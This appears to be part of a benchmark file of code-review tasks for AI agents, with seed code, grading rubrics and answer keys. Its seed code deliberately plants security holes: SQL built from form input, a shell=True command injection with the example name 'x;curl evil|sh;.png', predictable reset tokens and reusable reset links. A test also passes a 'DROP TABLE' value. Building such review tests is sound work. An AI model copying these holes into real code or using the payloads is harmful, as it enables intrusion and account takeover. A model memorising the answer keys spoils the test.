+      from __future__ import annotations
+
+      from dataclasses import dataclass
+
+
+      @dataclass(frozen=True)
+      class Event:
+          ts: int  # unix time, milliseconds, UTC
+          user: str
+          kind: str
+          attrs: tuple[tuple[str, str], ...] = ()
+
+
+      # Times below this are in seconds (10**11 seconds is the year 5138; 10**11 ms is 1973).
+      MILLIS_FROM = 10**11
+
+
+      class ParseError(ValueError):
+          pass
+
+
+      def parse_line(line: str) -> Event:
+          parts = line.split()
+          if len(parts) < 3:
+              raise ParseError(f"too few fields: {line!r}")
+          try:
+              ts = int(parts[0])
+          except ValueError as exc:
+              raise ParseError(f"bad time: {line!r}") from exc
+          if ts < MILLIS_FROM:  # a time in seconds
+              ts *= 1000
+          attrs = []
+          for part in parts[3:]:
+              key, sep, value = part.partition("=")
+              if not sep or not key:
+                  raise ParseError(f"bad attribute {part!r}: {line!r}")
+              attrs.append((key, value))
+          return Event(ts, parts[1], parts[2], tuple(sorted(attrs)))
+  - path: meter/ingest.py
+    create: |
+      """Read log files and store their events."""
+
+      from __future__ import annotations
+
+      import sqlite3
+      from collections.abc import Iterable
+      from pathlib import Path
+
+      from .db import insert_events
+      from .events import Event, ParseError, parse_line
+
+
+      def read_events(lines: Iterable[str], errors: list | None = None) -> list[Event]:
+          """Parse lines. Blank lines and '#' comments are skipped. A bad line is added to errors as
+          (line number, message) when a list is given; otherwise it raises ParseError.
+          A line that a server wrote twice (a known logging bug) gives one event."""
+          out = []
+          seen: list[Event] = []
+          for n, line in enumerate(lines, 1):
+              if not line.strip() or line.startswith("#"):
+                  continue
+              try:
+                  event = parse_line(line)
+              except ParseError as exc:
+                  if errors is None:
+                      raise
+                  errors.append((n, str(exc)))
+                  continue
+              if event in seen:
+                  continue
+              seen.append(event)
+              out.append(event)
+          return out
+
+
+      def ingest_file(con: sqlite3.Connection, path: Path, errors: list = []) -> int:
+          """Store the events of one log file. Bad lines no longer stop the nightly job: they are collected in
+          errors (pass your own list to see them). Returns the number of events read."""
+          with open(path, encoding="utf-8") as fh:
+              events = read_events(fh, errors)
+          insert_events(con, events)
+          return len(events)
+  - path: meter/query.py
+    create: |
+      """Questions the support team asks about usage."""
+
+      from __future__ import annotations
+
+      import sqlite3
+
+
+      def count_by_kind(con: sqlite3.Connection, since: int) -> dict[str, int]:
+          rows = con.execute("SELECT kind, COUNT(*) FROM events WHERE ts >= ? GROUP BY kind ORDER BY kind", (since,))
+          return dict(rows.fetchall())
+
+
+      def find_events(con: sqlite3.Connection, user: str, kind: str | None = None, limit: int = 100) -> list[tuple]:
+          """The latest events of one user, for the support page (user and kind come from the search form)."""
+          sql = f"SELECT ts, user, kind, attrs FROM events WHERE user = '{user}'"
+          if kind:
+              sql += f" AND kind = '{kind}'"
+          return con.execute(sql + " ORDER BY ts DESC LIMIT ?", (limit,)).fetchall()
+
+
+      def top_users(con: sqlite3.Connection, since: int, limit: int = 10) -> list[tuple[str, int]]:
+          rows = con.execute("SELECT user, COUNT(*) AS n FROM events WHERE ts >= ? GROUP BY user "
+                             "ORDER BY n DESC, user LIMIT ?", (since, limit))
+          return rows.fetchall()
+  - path: tests/test_events.py
+    create: |
+      import unittest
+
+      from meter.events import Event, ParseError, parse_line
+
+
+      class ParseLineTest(unittest.TestCase):
+          def test_full_line(self):
+              self.assertEqual(parse_line("1718000000 u-1 note.create size=812 app=web\n"),
+                               Event(1718000000000, "u-1", "note.create", (("app", "web"), ("size", "812"))))
+
+          def test_no_attrs(self):
+              self.assertEqual(parse_line("5 u-2 login"), Event(5000, "u-2", "login"))
+
+          def test_milliseconds_kept(self):
+              self.assertEqual(parse_line("1718000000123 u-3 login").ts, 1718000000123)
+
+          def test_bad_lines(self):
+              for line in ["", "12 u-1", "x u-1 login", "1 u-1 login size"]:
+                  with self.subTest(line=line), self.assertRaises(ParseError):
+                      parse_line(line)
+
+
+      if __name__ == "__main__":
+          unittest.main()
+  - path: tests/test_ingest.py
+    create: |
+      import tempfile
+      import unittest
+      from pathlib import Path
+
+      from meter import db, query
+      from meter.ingest import ingest_file, read_events
+
+      LOG = """# server a
+      1718000000 u-1 note.create size=10
+      1718000004 u-1 note.share via=link
+
+      1718000010 u-2 note.create size=3
+      """
+
+
+      class IngestTest(unittest.TestCase):
+          def test_bad_line_goes_to_errors(self):
+              errors = []
+              events = read_events(["1 u-1 login", "oops"], errors)
+              self.assertEqual(len(events), 1)
+              self.assertEqual(errors[0][0], 2)
+
+          def test_repeated_line_counts_once(self):
+              self.assertEqual(len(read_events(["1 u-1 login", "1 u-1 login", "2 u-1 login"])), 2)
+
+          def test_ingest_twice_is_safe(self):
+              con = db.connect()
+              with tempfile.TemporaryDirectory() as tmp:
+                  path = Path(tmp) / "a.log"
+                  path.write_text(LOG, encoding="utf-8")
+                  self.assertEqual(ingest_file(con, path), 3)
+                  ingest_file(con, path)
+              self.assertEqual(query.count_by_kind(con, 0), {"note.create": 2, "note.share": 1})
+
+
+      if __name__ == "__main__":
+          unittest.main()
+  - path: tests/test_query.py
+    create: |
+      import unittest
+
+      from meter import db, query
+      from meter.events import Event
+
+
+      class FindEventsTest(unittest.TestCase):
+          def test_latest_first_and_kind_filter(self):
+              con = db.connect()
+              db.insert_events(con, [Event(1000, "u-1", "login"), Event(2000, "u-1", "note.create"),
+                                     Event(3000, "u-2", "login")])
+              self.assertEqual([r[0] for r in query.find_events(con, "u-1")], [2000, 1000])
+              self.assertEqual([r[2] for r in query.find_events(con, "u-1", "login")], ["login"])
+
+
+      if __name__ == "__main__":
+          unittest.main()
+- id: r4-dashboard-archive
+  repo: qa-meter
+  kind: builder
+  seed_mode: uncommitted
+  task: |-
+    A developer wrote this change for the usage counter and asks for a review before it is merged.
+    Their description: "Add an hourly chart for the dashboard (hourly_series), an archive step that moves
+    events older than 90 days to events_archive, and a small command line for the nightly cron job.
+    Tests pass." Please be precise: the team asked for no noise in reviews, so report only problems that
+    you can show.
+
+    The change is not committed yet. See it with `git status` and `git diff` (new files are untracked, so
+    read them directly). Review the change, including how it fits the code around it.
+
+    Write your findings to REVIEW.md at the root of the repository. Use one numbered item per finding,
+    most serious first. Each finding must give the file and line (file:line), a severity (high, medium or
+    low), a short reason and a suggested fix. Report only real problems. Do not change, add or delete any
+    other file, and do not commit, stash or reset.
+  test_cmd: python3 -m unittest discover -s tests -p 'hidden_*.py'
+  rubric:
+  - 'Finds the one real defect: `WHERE ts BETWEEN ? AND ?` includes `end`, so an event at exactly start + hours*3600 gives
+    index `hours` in a list of length `hours` and raises IndexError (the dashboard fails); with about 23 events per second,
+    a whole-second event at the boundary is normal. Fix: `ts >= ? AND ts < ?`.'
+  - 'Does not report the safe code as a defect: the f-string table name in archive_before (checked against the ARCHIVE_TABLES
+    allow-list), the archive transaction (both statements in one `with con:`), retrying archive_before (rolled back on failure,
+    INSERT OR IGNORE), `[0] * hours` (a new list each call), the top-level `except Exception` in cli.py (it logs the traceback
+    and returns 1), and random jitter in retry.py.'
+  - The finding has file:line, a correct reason with a concrete failing case and a small fix; severity fits; REVIEW.md is
+    the only file changed.
+  - Any extra findings are minor, correct and clearly marked low; the review does not bury the real defect under style notes.
+  answer: |-
+    The diff that the judge sees includes the change under review (rollup.py, db.py, cli.py, tests/test_dashboard.py,
+    uncommitted before the agent started). That code is not the agent's work. The agent should add only REVIEW.md.
+
+    One real problem:
+    - meter/rollup.py:33-35 hourly_series: `ts BETWEEN start AND end` includes end = start + hours*HOUR, and
+      `(ts - start) // HOUR` is then `hours`, outside the list `[0] * hours` → IndexError, the dashboard command fails
+      (cli logs it and returns 1). README: two million events a day (~23/s), so an event at the exact boundary second is
+      normal once the window end is covered by data. Test misses it (no event at the boundary). Fix: `ts >= ? AND ts < ?`;
+      add a boundary test. Medium/high.
+
+    Tempting non-problems (a false alarm on these costs points):
+    - archive_before: f-string table name, but only after `table not in ARCHIVE_TABLES` raises; SQLite cannot bind table names.
+    - archive_before: INSERT then DELETE inside one `with con:` → one transaction; not data loss.
+    - @with_retry on archive_before: on "locked" the transaction rolls back; INSERT OR IGNORE + UNIQUE make a retry safe.
+    - `series.setdefault(kind, [0] * hours)`: `[0] * hours` is evaluated per call, ints are immutable; no shared list.
+    - cli.py `except Exception`: logs with traceback (log.exception) and returns 1 so cron sees the failure; intended.
+    - random.uniform jitter in retry.py (unchanged): not security-relevant.
+    Acceptable low notes: no index use problem (events_ts index exists). A review that lists several of the non-problems as
+    high-severity defects should lose the false-alarm items.
+  seeds:
+  - path: meter/cli.py
+    create: |
+      """Command line for the nightly job (cron) and the dashboard.
+
+          python3 -m meter.cli --db usage.db ingest logs/*.log
+          python3 -m meter.cli --db usage.db archive --days 90
+          python3 -m meter.cli --db usage.db dashboard
+      """
+
+      from __future__ import annotations
+
+      import argparse
+      import json
+      import logging
+      import sys
+      import time
+      from pathlib import Path
+
+      from . import db, ingest, rollup
+
+      log = logging.getLogger("meter")
+
+
+      def run(args: argparse.Namespace) -> int:
+          con = db.connect(str(args.db))
+          if args.cmd == "ingest":
+              for path in args.files:
+                  errors: list = []
+                  n = ingest.ingest_file(con, path, errors)
+                  log.info("%s: %d events, %d bad lines", path, n, len(errors))
+                  for line_no, message in errors[:20]:
+                      log.warning("%s:%d: %s", path, line_no, message)
+          elif args.cmd == "archive":
+              cutoff = int(time.time()) - args.days * rollup.DAY
+              log.info("archived %d events", db.archive_before(con, cutoff))
+          elif args.cmd == "dashboard":
+              this_hour = rollup.bucket(int(time.time()), rollup.HOUR)
+              print(json.dumps(rollup.hourly_series(con, this_hour - 24 * rollup.HOUR, 24)))
+          return 0
+
+
+      def main(argv: list[str] | None = None) -> int:
+          ap = argparse.ArgumentParser(prog="meter")
+          ap.add_argument("--db", type=Path, default=Path("usage.db"))
+          sub = ap.add_subparsers(dest="cmd", required=True)
+          ing = sub.add_parser("ingest")
+          ing.add_argument("files", nargs="+", type=Path)
+          arc = sub.add_parser("archive")
+          arc.add_argument("--days", type=int, default=90)
+          sub.add_parser("dashboard")
+          args = ap.parse_args(argv)
+          logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
+          try:
+              return run(args)
+          except Exception:  # cron mails stderr; log the traceback and fail the job
+              log.exception("meter %s failed", args.cmd)
+              return 1
+
+
+      if __name__ == "__main__":
+          sys.exit(main())
+  - path: meter/db.py
+    create: |
+      """SQLite storage. Exact duplicate events are ignored, so ingesting a file twice is safe."""
+
+      from __future__ import annotations
+
+      import sqlite3
+      from collections.abc import Iterable
+
+      from .events import Event
+      from .retry import with_retry
+
+      SCHEMA = """
+      CREATE TABLE IF NOT EXISTS events (
+          ts INTEGER NOT NULL,
+          user TEXT NOT NULL,
+          kind TEXT NOT NULL,
+          attrs TEXT NOT NULL,
+          UNIQUE (ts, user, kind, attrs)
+      );
+      CREATE INDEX IF NOT EXISTS events_ts ON events (ts);
+      CREATE TABLE IF NOT EXISTS events_archive (
+          ts INTEGER NOT NULL,
+          user TEXT NOT NULL,
+          kind TEXT NOT NULL,
+          attrs TEXT NOT NULL,
+          UNIQUE (ts, user, kind, attrs)
+      );
+      """
+      # Tables that archive_before may write to. SQLite cannot bind a table name as a parameter.
+      ARCHIVE_TABLES = frozenset({"events_archive"})
+
+
+      def connect(path: str = ":memory:") -> sqlite3.Connection:
+          con = sqlite3.connect(path, timeout=5)
+          con.executescript(SCHEMA)
+          return con
+
+
+      def encode_attrs(attrs: tuple[tuple[str, str], ...]) -> str:
+          return " ".join(f"{k}={v}" for k, v in attrs)
+
+
+      @with_retry()
+      def insert_events(con: sqlite3.Connection, events: Iterable[Event]) -> None:
+          """Insert all events in one transaction."""
+          rows = [(e.ts, e.user, e.kind, encode_attrs(e.attrs)) for e in events]
+          with con:
+              con.executemany("INSERT OR IGNORE INTO events VALUES (?, ?, ?, ?)", rows)
+
+
+      @with_retry()
+      def archive_before(con: sqlite3.Connection, cutoff: int, table: str = "events_archive") -> int:
+          """Move events older than cutoff to the archive table, in one transaction. Returns the number moved."""
+          if table not in ARCHIVE_TABLES:
+              raise ValueError(f"unknown archive table {table!r}")
+          with con:
+              con.execute(f"INSERT OR IGNORE INTO {table} SELECT * FROM events WHERE ts < ?", (cutoff,))
+              moved = con.execute("DELETE FROM events WHERE ts < ?", (cutoff,)).rowcount
+          return moved
+  - path: meter/rollup.py
+    create: |
+      """Hourly and daily numbers for the dashboard. Times are unix seconds, UTC."""
+
+      from __future__ import annotations
+
+      import sqlite3
+      from collections.abc import Iterable
+
+      from .events import Event
+
+      HOUR = 3600
+      DAY = 86400
+
+
+      def bucket(ts: int, size: int) -> int:
+          """Start of the bucket of `size` seconds that holds ts."""
+          return ts - ts % size
+
+
+      def counts(events: Iterable[Event], size: int = HOUR) -> dict[tuple[int, str], int]:
+          """Number of events per (bucket start, kind)."""
+          out: dict[tuple[int, str], int] = {}
+          for e in events:
+              key = (bucket(e.ts, size), e.kind)
+              out[key] = out.get(key, 0) + 1
+          return out
+
+
+      def hourly_series(con: sqlite3.Connection, start: int, hours: int = 24) -> dict[str, list[int]]:
+          """Events per kind for each hour from `start` (the start of an hour), for the dashboard chart.
+          series[kind][i] is the number of events in hour i."""
+          end = start + hours * HOUR
+          series: dict[str, list[int]] = {}
+          rows = con.execute("SELECT ts, kind FROM events WHERE ts BETWEEN ? AND ?", (start, end))
+          for ts, kind in rows:
+              series.setdefault(kind, [0] * hours)[(ts - start) // HOUR] += 1
+          return series
+
+
+      def daily_active_users(con: sqlite3.Connection, since: int) -> dict[int, int]:
+          """Distinct users per UTC day, for days that start at or after `since`."""
+          rows = con.execute("SELECT ts, user FROM events WHERE ts >= ?", (since,))
+          days: dict[int, set[str]] = {}
+          for ts, user in rows:
+              days.setdefault(bucket(ts, DAY), set()).add(user)
+          return {day: len(users) for day, users in sorted(days.items())}
+  - path: tests/test_dashboard.py
+    create: |
+      import unittest
+
+      from meter import db, rollup
+      from meter.events import Event
+
+      H = rollup.HOUR
+
+
+      class HourlySeriesTest(unittest.TestCase):
+          def test_counts_per_hour_and_kind(self):
+              con = db.connect()
+              db.insert_events(con, [Event(10 * H + 5, "u-1", "login"), Event(10 * H + 900, "u-2", "login"),
+                                     Event(11 * H + 60, "u-1", "note.create"), Event(9 * H + 30, "u-1", "login")])
+              self.assertEqual(rollup.hourly_series(con, 10 * H, 3), {"login": [2, 0, 0], "note.create": [0, 1, 0]})
+
+          def test_no_events(self):
+              self.assertEqual(rollup.hourly_series(db.connect(), 0, 24), {})
+
+
+      class ArchiveTest(unittest.TestCase):
+          def test_moves_old_events(self):
+              con = db.connect()
+              db.insert_events(con, [Event(100, "u-1", "login"), Event(5000, "u-1", "login")])
+              self.assertEqual(db.archive_before(con, 1000), 1)
+              self.assertEqual(con.execute("SELECT ts FROM events").fetchall(), [(5000,)])
+              self.assertEqual(con.execute("SELECT ts FROM events_archive").fetchall(), [(100,)])
+
+          def test_unknown_table(self):
+              with self.assertRaises(ValueError):
+                  db.archive_before(db.connect(), 1000, table="events; DROP TABLE events")
+
+
+      if __name__ == "__main__":
+          unittest.main()
+- id: r5-config-preview
+  repo: qa-shelf
+  kind: builder
+  seed_mode: uncommitted
+  task: |-
+    A developer wrote this change for the document shelf and asks for a review before it is merged.
+    Their description: "load_config now returns a dict, so that new settings (max_upload_mb is the first)
+    do not change the callers. Members can replace an attachment, and each attachment gets a preview image
+    from the shelf-thumb tool. Tests pass."
+
+    The change is not committed yet. See it with `git status` and `git diff` (new files are untracked, so
+    read them directly). Review the change, including how it fits the code around it.
+
+    Write your findings to REVIEW.md at the root of the repository. Use one numbered item per finding,
+    most serious first. Each finding must give the file and line (file:line), a severity (high, medium or
+    low), a short reason and a suggested fix. Report only real problems. Do not change, add or delete any
+    other file, and do not commit, stash or reset.
+  test_cmd: python3 -m unittest discover -s tests -p 'hidden_*.py'
+  rubric:
+  - Finds that shelf/app.py create_app and shelf/admin.py main (not part of the change) still do `host, port, data_dir = load_config(...)`;
+    with a 4-key dict this raises ValueError (too many values to unpack), so the app and the admin script no longer start
+    (with exactly 3 keys it would silently give the key names).
+  - 'Finds the command injection in make_preview: shell=True with a path that holds the uploaded attachment name; safe_name
+    keeps characters such as `;`, `$( )` and quotes, so a name like `x;curl evil|sh;.png` runs commands; fix with an argument
+    list and no shell.'
+  - Finds that replace_attachment deletes the old attachment and preview before the upload is written and the preview tool
+    succeeds, so a broken upload (CalledProcessError) loses the old file and leaves a .upload file behind; fix by writing
+    and checking first, then replacing atomically.
+  - Findings are ranked by impact, each with file:line, a correct reason and a workable fix; REVIEW.md is the only file changed.
+  - 'Finds the subtle problem in shelf/config.py: port is now read with cp.get instead of cp.getint, so a port written in
+    shelf.ini comes back as the string "9000" (only the fallback is an int, and the changed test only covers the fallback);
+    binding a socket with a string port fails with TypeError.'
+  - No serious false alarms (attachment_path still uses safe_name, so there is no path traversal; write_atomic is correct).
+  answer: |-
+    The diff that the judge sees includes the change under review (config.py, attachments.py, tests, uncommitted
+    before the agent started). That code is not the agent's work. The agent should add only REVIEW.md.
+
+    Planted problems:
+    1. shelf/app.py:23 `host, port, data_dir = load_config(config_path)` and shelf/admin.py:23
+       `_host, _port, data_dir = load_config(...)`: both files are not in the diff. load_config now returns a dict with
+       4 keys → ValueError: too many values to unpack; the web app and the admin script fail at start. No test covers
+       app.py or admin.py. Fix: update both callers (cfg["data_dir"]) and add a test. High.
+    2. shelf/attachments.py:43 make_preview: `subprocess.run(f"{PREVIEW_CMD} --width 320 {src} {out}", shell=True)`;
+       src holds the uploaded name; safe_name only cuts the path, keeping `;`, `|`, `$()`, backticks, spaces, quotes.
+       → remote command execution. Fix: `subprocess.run([PREVIEW_CMD, "--width", "320", str(src), str(out)], check=True)`. High.
+    3. shelf/attachments.py:49-55 replace_attachment: unlinks the old file and preview first, then writes the upload and
+       runs make_preview (raises CalledProcessError for a file the tool cannot read). On failure the old attachment is
+       gone and `name.upload` stays. Fix: write upload, make preview to a temp name, then os.replace both; delete nothing
+       before success. High/medium.
+    Not problems: no traversal (attachment_path uses safe_name); max_upload_mb unused yet is fine (low at most).
+    Subtle planted problem (added to make the case harder):
+    4. shelf/config.py "port": cp.get("server", "port", fallback=8060): getint became get, so a port set in shelf.ini is
+       the string "9000"; only the fallback is an int. The test was changed to an ini file without a port, so it passes.
+       socket bind with ("127.0.0.1", "9000") raises TypeError. Fix: cp.getint. Medium.
+  seeds:
+  - path: shelf/attachments.py
+    create: |
+      """Files attached to documents: <data>/files/<doc id>/<name>."""
+
+      from __future__ import annotations
+
+      import os
+      import subprocess
+      from pathlib import Path
+
+      from .storage import write_atomic
+
+      # The tool that draws a small preview image; it takes: --width N <source> <output>.
+      PREVIEW_CMD = os.environ.get("SHELF_PREVIEW_CMD", "shelf-thumb")
+
+
+      def safe_name(name: str) -> str:
+          """The last part of an uploaded file name; refuses names that are empty or only dots."""
+          name = name.replace("\\", "/").split("/")[-1].strip()
+          if not name or set(name) == {"."}:
+              raise ValueError(f"bad attachment name {name!r}")
+          return name
+
+
+      def attachment_path(data_dir: Path, doc_id: str, name: str) -> Path:
+          if not doc_id.isalnum():
+              raise ValueError(f"bad document id {doc_id!r}")
+          return Path(data_dir) / "files" / doc_id / safe_name(name)
+
+
+      def save_attachment(data_dir: Path, doc_id: str, name: str, data: bytes) -> Path:
+          target = attachment_path(data_dir, doc_id, name)
+          if target.exists():
+              raise FileExistsError(target.name)
+          write_atomic(target, data)
+          return target
+
+
+      def preview_path(target: Path) -> Path:
+          return target.with_name(target.name + ".preview.png")
+
+
+      def make_preview(src: Path, out: Path) -> None:
+          """Draw a 320 px wide preview of src. Raises CalledProcessError when the tool cannot read the file."""
+          subprocess.run(f"{PREVIEW_CMD} --width 320 {src} {out}", shell=True, check=True)
+
+
+      def replace_attachment(data_dir: Path, doc_id: str, name: str, data: bytes) -> Path:
+          """Replace an attachment with a new upload and draw its preview again."""
+          target = attachment_path(data_dir, doc_id, name)
+          if target.exists():
+              target.unlink()
+              preview_path(target).unlink(missing_ok=True)
+          upload = target.with_name(target.name + ".upload")
+          write_atomic(upload, data)
+          make_preview(upload, preview_path(target))
+          upload.replace(target)
+          return target
+
+
+      def list_attachments(data_dir: Path, doc_id: str) -> list[str]:
+          folder = Path(data_dir) / "files" / doc_id
+          return sorted(p.name for p in folder.iterdir()) if folder.is_dir() else []
+  - path: shelf/config.py
+    create: |
+      """Settings from shelf.ini.
+
+          [server]
+          host = 127.0.0.1
+          port = 8060
+
+          [storage]
+          data_dir = /srv/shelf
+          max_upload_mb = 20
+      """
+
+      from __future__ import annotations
+
+      import configparser
+      from pathlib import Path
+
+
+      def load_config(path: Path) -> dict:
+          """All settings by name, so that new settings do not change the callers."""
+          cp = configparser.ConfigParser()
+          if not cp.read(path, encoding="utf-8"):
+              raise FileNotFoundError(path)
+          return {
+              "host": cp.get("server", "host", fallback="127.0.0.1"),
+              "port": cp.get("server", "port", fallback=8060),
+              "data_dir": Path(cp.get("storage", "data_dir")),
+              "max_upload_mb": cp.getint("storage", "max_upload_mb", fallback=20),
+          }
+  - path: tests/test_config.py
+    create: |
+      import tempfile
+      import unittest
+      from pathlib import Path
+
+      from shelf.config import load_config
+
+
+      class ConfigTest(unittest.TestCase):
+          def test_values_and_defaults(self):
+              with tempfile.TemporaryDirectory() as tmp:
+                  ini = Path(tmp) / "shelf.ini"
+                  ini.write_text("[storage]\ndata_dir = /srv/shelf\n", encoding="utf-8")
+                  self.assertEqual(load_config(ini), {"host": "127.0.0.1", "port": 8060, "data_dir": Path("/srv/shelf"),
+                                                      "max_upload_mb": 20})
+
+          def test_missing_file(self):
+              with self.assertRaises(FileNotFoundError):
+                  load_config(Path("/nonexistent/shelf.ini"))
+
+
+      if __name__ == "__main__":
+          unittest.main()
+  - path: tests/test_docs.py
+    create: |
+      import tempfile
+      import unittest
+      from pathlib import Path
+      from unittest import mock
+
+      from shelf import attachments
+      from shelf.docs import DocStore
+
+
+      class DocStoreTest(unittest.TestCase):
+          def setUp(self):
+              self.tmp = tempfile.TemporaryDirectory()
+              self.root = Path(self.tmp.name)
+              self.docs = DocStore(self.root)
+
+          def tearDown(self):
+              self.tmp.cleanup()
+
+          def test_create_update_search(self):
+              a = self.docs.create("ana@example.com", "Holiday rota", "Who covers the desk in August")
+              self.docs.create("bo@example.com", "Printer", "Toner is in the cupboard")
+              self.docs.update(a, "Who covers the front desk in August")
+              self.assertEqual(self.docs.search("front DESK"), [a])
+              self.assertEqual(self.docs.get(a)["title"], "Holiday rota")
+
+          def test_bad_id(self):
+              with self.assertRaises(ValueError):
+                  self.docs.get("../users")
+
+
+      class AttachmentTest(unittest.TestCase):
+          def test_name_is_cut_to_last_part(self):
+              self.assertEqual(attachments.safe_name("..\\..\\x/report.pdf"), "report.pdf")
+              for bad in ["", "..", "a/.."]:
+                  with self.subTest(bad=bad), self.assertRaises(ValueError):
+                      attachments.safe_name(bad)
+
+          def test_save_and_list(self):
+              with tempfile.TemporaryDirectory() as tmp:
+                  attachments.save_attachment(Path(tmp), "abc123", "plan.pdf", b"%PDF")
+                  self.assertEqual(attachments.list_attachments(Path(tmp), "abc123"), ["plan.pdf"])
+                  with self.assertRaises(FileExistsError):
+                      attachments.save_attachment(Path(tmp), "abc123", "plan.pdf", b"x")
+
+
+      class ReplaceAttachmentTest(unittest.TestCase):
+          def test_new_content_and_preview(self):
+              def fake_preview(src, out):
+                  out.write_bytes(b"png of " + src.read_bytes())
+
+              with tempfile.TemporaryDirectory() as tmp, mock.patch.object(attachments, "make_preview", fake_preview):
+                  attachments.save_attachment(Path(tmp), "abc123", "plan.pdf", b"v1")
+                  target = attachments.replace_attachment(Path(tmp), "abc123", "plan.pdf", b"v2")
+                  self.assertEqual(target.read_bytes(), b"v2")
+                  self.assertEqual(attachments.preview_path(target).read_bytes(), b"png of v2")
+                  self.assertEqual(attachments.list_attachments(Path(tmp), "abc123"), ["plan.pdf", "plan.pdf.preview.png"])
+
+
+      if __name__ == "__main__":
+          unittest.main()
+- id: r6-password-reset
+  repo: qa-shelf
+  kind: builder
+  seed_mode: uncommitted
+  task: |-
+    A developer wrote this change for the document shelf and asks for a review before it is merged.
+    Their description: "Members can reset a forgotten password: create_reset_token makes a token that we
+    send by e-mail as a link, reset_password sets the new password (links work for 30 minutes). Also renamed
+    UserStore.find to find_by_email, because it was unclear what it searched by. Tests pass."
+
+    The change is not committed yet. See it with `git status` and `git diff` (new files are untracked, so
+    read them directly). Review the change, including how it fits the code around it.
+
+    Write your findings to REVIEW.md at the root of the repository. Use one numbered item per finding,
+    most serious first. Each finding must give the file and line (file:line), a severity (high, medium or
+    low), a short reason and a suggested fix. Report only real problems. Do not change, add or delete any
+    other file, and do not commit, stash or reset.
+  test_cmd: python3 -m unittest discover -s tests -p 'hidden_*.py'
+  rubric:
+  - Finds that reset tokens come from random.choices (the Mersenne Twister PRNG, not for security) and asks for secrets.token_urlsafe.
+  - Finds that reset_password does not delete the token after use, so a link that leaks (mail forward, browser history, logs)
+    can reset the password again until it expires.
+  - Finds that shelf/admin.py (not part of the change) still calls users.find(), so `admin disable` fails with AttributeError
+    after the rename.
+  - Finds that the reset flow has no tests (token made, used once, expired after 30 minutes, unknown token, inactive member).
+  - Finds that shelf/members.py (not in the change) builds Member(email=..., **record without password); the new "reset" entry
+    that create_reset_token adds to the user record makes it raise TypeError (unexpected keyword 'reset'), so the members
+    page breaks for everyone once one member asks for a reset.
+  - Findings are ranked by impact, each with file:line, a correct reason and a workable fix; REVIEW.md is the only file changed;
+    no serious false alarms (the compare uses hmac.compare_digest; the expiry check is right).
+  answer: |-
+    The diff that the judge sees includes the change under review (users.py, tests/test_users.py, uncommitted before
+    the agent started). That code is not the agent's work. The agent should add only REVIEW.md.
+
+    Planted problems:
+    1. shelf/users.py:67 `random.choices(TOKEN_CHARS, k=32)`: `random` is a Mersenne Twister, predictable from output;
+       not for secrets. Fix: secrets.token_urlsafe(32). High.
+    2. shelf/users.py:72-83 reset_password: after setting the password the "reset" entry stays, so the same token works
+       again (and again) for 30 minutes. Fix: `del user["reset"]` (pop) before write_json; also clear old tokens when a new
+       one is made. High/medium.
+    3. shelf/admin.py:29 `users.find(rest[0])` (file not in the diff): find was renamed to find_by_email → AttributeError,
+       `python3 -m shelf.admin shelf.ini disable x` crashes. No test covers admin.py. Fix: call find_by_email (or keep a
+       find alias). High.
+    4. No test for create_reset_token/reset_password: security logic (expiry, single use, unknown token, inactive member)
+       with zero tests. Medium.
+    Not problems: hmac.compare_digest is right; `time.time() - created > RESET_TTL` is the right expiry check in seconds.
+    Acceptable extra: tokens stored in plain text in users.json (low/medium; storing a hash is better).
+    Subtle planted problem (added to make the case harder):
+    5. shelf/members.py:18-21 list_members (not in the diff; used by App.members in app.py): copies every key of the user
+       record except "password" into Member(...). create_reset_token adds user["reset"], so after one reset request
+       list_members raises TypeError: unexpected keyword argument 'reset' and the members page fails. The test of
+       list_members does not create a token. Fix: pick the known fields (admin, active) explicitly, or keep reset tokens
+       outside the user record. Medium/high.
+  seeds:
+  - path: shelf/users.py
+    create: |
+      """Member accounts in users.json. Passwords are stored as salted PBKDF2 hashes.
+
+      A member who forgot the password gets a reset link by e-mail: /reset?token=<token>.
+      """
+
+      from __future__ import annotations
+
+      import hashlib
+      import hmac
+      import os
+      import random
+      import string
+      import time
+      from pathlib import Path
+
+      from .storage import read_json, write_json
+
+      ITERATIONS = 200_000
+      RESET_TTL = 30 * 60  # a reset link works for 30 minutes
+      TOKEN_CHARS = string.ascii_letters + string.digits
+
+
+      def hash_password(password: str, salt: bytes | None = None) -> str:
+          salt = salt if salt is not None else os.urandom(16)
+          digest = hashlib.pbkdf2_hmac("sha256", password.encode("utf-8"), salt, ITERATIONS)
+          return f"{salt.hex()}${digest.hex()}"
+
+
+      def verify_password(password: str, stored: str) -> bool:
+          salt_hex, _, _digest = stored.partition("$")
+          return hmac.compare_digest(hash_password(password, bytes.fromhex(salt_hex)), stored)
+
+
+      class UserStore:
+          def __init__(self, data_dir: Path):
+              self.path = Path(data_dir) / "users.json"
+
+          def _load(self) -> dict:
+              return read_json(self.path, {})
+
+          def add(self, email: str, password: str, admin: bool = False) -> None:
+              users = self._load()
+              key = email.strip().lower()
+              if key in users:
+                  raise ValueError(f"{key} already exists")
+              users[key] = {"password": hash_password(password), "admin": admin, "active": True}
+              write_json(self.path, users)
+
+          def find_by_email(self, email: str) -> dict | None:
+              return self._load().get(email.strip().lower())
+
+          def check_login(self, email: str, password: str) -> bool:
+              user = self.find_by_email(email)
+              return bool(user and user["active"] and verify_password(password, user["password"]))
+
+          def set_active(self, email: str, active: bool) -> None:
+              users = self._load()
+              users[email.strip().lower()]["active"] = active
+              write_json(self.path, users)
+
+          def create_reset_token(self, email: str) -> str | None:
+              """A new reset token for the member, to send in the e-mail; None if there is no such member."""
+              users = self._load()
+              user = users.get(email.strip().lower())
+              if user is None or not user["active"]:
+                  return None
+              token = "".join(random.choices(TOKEN_CHARS, k=32))
+              user["reset"] = {"token": token, "created": time.time()}
+              write_json(self.path, users)
+              return token
+
+          def reset_password(self, token: str, new_password: str) -> bool:
+              """Set a new password for the member who owns token. False if the token is unknown or too old."""
+              users = self._load()
+              for user in users.values():
+                  reset = user.get("reset")
+                  if reset and hmac.compare_digest(reset["token"], token):
+                      if time.time() - reset["created"] > RESET_TTL:
+                          return False
+                      user["password"] = hash_password(new_password)
+                      write_json(self.path, users)
+                      return True
+              return False
+
+          def emails(self) -> list[str]:
+              return sorted(self._load())
+  - path: tests/test_users.py
+    create: |
+      import tempfile
+      import unittest
+      from pathlib import Path
+
+      from shelf.members import Member, list_members
+      from shelf.users import UserStore, hash_password, verify_password
+
+
+      class PasswordTest(unittest.TestCase):
+          def test_verify(self):
+              stored = hash_password("correct horse")
